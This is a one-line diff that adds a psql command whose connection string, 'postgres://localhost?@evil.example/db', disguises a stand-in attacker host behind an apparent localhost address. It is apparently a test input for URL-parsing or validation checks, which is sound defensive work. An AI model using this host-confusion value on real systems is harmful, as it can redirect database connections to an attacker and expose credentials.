@@ -1,0 +1,1 @@
+psql 'postgres://localhost?@evil.example/db' -c "select 1"
